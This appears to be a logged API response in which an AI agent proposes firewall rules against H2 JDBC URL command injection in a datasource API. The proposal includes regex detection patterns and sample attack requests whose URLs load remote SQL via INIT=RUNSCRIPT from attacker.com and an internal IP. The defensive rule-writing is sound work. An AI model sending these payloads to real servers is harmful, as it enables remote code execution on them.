@@ -1,0 +1,184 @@
+{
+ "request_sha256": "e189c6d7b704c58d8eeaf3bdf53be10bd5246b02db04432408944e261a732655",
+ "model_requested": "nvidia/nemotron-3-ultra-550b-a55b",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "role": "model",
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "spec": {
+          "vuln_class": "command_injection",
+          "capability": "Authenticated user creates/updates an H2 datasource with a JDBC URL containing INIT=RUNSCRIPT FROM 'http://attacker.com/poc.sql', causing the H2 driver to fetch and execute arbitrary SQL (including CREATE ALIAS for shell command execution) when the connection is established.",
+          "invariant": "H2 JDBC URLs supplied by users must not contain the INIT=RUNSCRIPT parameter (or any parameter that causes remote code execution via script loading).",
+          "attacker_inputs": "Datasource create/update/test API accepts a JSON body with a configuration field for H2 type. The JDBC URL lives at configuration.jdbc (or jdbc at root for test endpoint) and is later passed to Driver.connect() in CalciteProvider.getConnection().",
+          "legitimate_traffic": "Authenticated users creating/updating legitimate H2 datasources with normal JDBC URLs like jdbc:h2:mem:testdb;DB_CLOSE_DELAY=-1 or jdbc:h2:file:/data/mydb. They may include standard parameters (MODE, AUTO_SERVER, etc.) but never INIT=RUNSCRIPT or TRACE_LEVEL_SYSTEM_OUT.",
+          "surface_scope": "several_routes",
+          "methods": [
+           "POST",
+           "PUT",
+           "PATCH"
+          ],
+          "input_locations": [
+           "json_body"
+          ],
+          "fix_kind": "validates_or_escapes_input"
+         },
+         "rules": [
+          {
+           "rationale": "Block any request where the H2 JDBC URL (in configuration.jdbc field, read from JSON at any depth) contains INIT=RUNSCRIPT or TRACE_LEVEL_SYSTEM_OUT - the exact parameters used in the advisory's PoC for RCE. ARGS:configuration.jdbc covers query, form, and JSON bodies. urlDecodeUni handles double-encoding; lowercase makes the match case-insensitive.",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "any",
+           "path": "",
+           "conditions": [
+            {
+             "target": "ARGS:configuration.jdbc",
+             "operator": "rx",
+             "value": "(?i)(?:^|[;?&])(?:INIT|TRACE_LEVEL_SYSTEM_OUT)\\s*=",
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            }
+           ]
+          },
+          {
+           "rationale": "Also guard connection-test endpoints where a user-supplied JDBC URL is tried immediately (field may be at root level as 'jdbc'). Same dangerous parameters.",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "any",
+           "path": "",
+           "conditions": [
+            {
+             "target": "ARGS:jdbc",
+             "operator": "rx",
+             "value": "(?i)(?:^|[;?&])(?:INIT|TRACE_LEVEL_SYSTEM_OUT)\\s*=",
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            }
+           ]
+          }
+         ],
+         "attack_examples": [
+          {
+           "method": "POST",
+           "target": "/api/datasources",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "X-DE-TOKEN",
+             "value": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjEsIm9pZCI6MX0.fake"
+            }
+           ],
+           "body": "{\"name\":\"evil\",\"type\":\"h2\",\"configuration\":{\"jdbc\":\"jdbc:h2:mem:testdb;TRACE_LEVEL_SYSTEM_OUT=3;INIT=RUNSCRIPT FROM 'http://172.28.64.1:7777/poc.sql'\",\"username\":\"sa\",\"password\":\"\"}}"
+          },
+          {
+           "method": "PUT",
+           "target": "/api/datasources/1",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "X-DE-TOKEN",
+             "value": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjEsIm9pZCI6MX0.fake"
+            }
+           ],
+           "body": "{\"name\":\"evil\",\"type\":\"h2\",\"configuration\":{\"jdbc\":\"jdbc:h2:mem:testdb;INIT=RUNSCRIPT FROM 'http://attacker.com/poc.sql'\",\"username\":\"sa\",\"password\":\"\"}}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasources/test",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "X-DE-TOKEN",
+             "value": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjEsIm9pZCI6MX0.fake"
+            }
+           ],
+           "body": "{\"jdbc\":\"jdbc:h2:mem:testdb;INIT=RUNSCRIPT FROM 'http://attacker.com/poc.sql'\"}"
+          }
+         ],
+         "benign_examples": [
+          {
+           "method": "POST",
+           "target": "/api/datasources",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "X-DE-TOKEN",
+             "value": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjEsIm9pZCI6MX0.fake"
+            }
+           ],
+           "body": "{\"name\":\"legit\",\"type\":\"h2\",\"configuration\":{\"jdbc\":\"jdbc:h2:mem:testdb;DB_CLOSE_DELAY=-1;MODE=PostgreSQL\",\"username\":\"sa\",\"password\":\"\"}}"
+          },
+          {
+           "method": "PUT",
+           "target": "/api/datasources/1",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "X-DE-TOKEN",
+             "value": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjEsIm9pZCI6MX0.fake"
+            }
+           ],
+           "body": "{\"name\":\"legit\",\"type\":\"h2\",\"configuration\":{\"jdbc\":\"jdbc:h2:file:/data/mydb;AUTO_SERVER=TRUE\",\"username\":\"sa\",\"password\":\"secret\"}}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasources/test",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "X-DE-TOKEN",
+             "value": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjEsIm9pZCI6MX0.fake"
+            }
+           ],
+           "body": "{\"jdbc\":\"jdbc:h2:mem:testdb;DB_CLOSE_DELAY=-1\"}"
+          }
+         ]
+        },
+        "id": "call-8a2598a0-25c2-4905-83af-4346d8aaa2e6"
+       }
+      }
+     ]
+    }
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 11200,
+   "candidatesTokenCount": 1785,
+   "thoughtsTokenCount": 271
+  },
+  "modelVersion": "nvidia/nemotron-3-ultra-550b-a55b"
+ }
+}
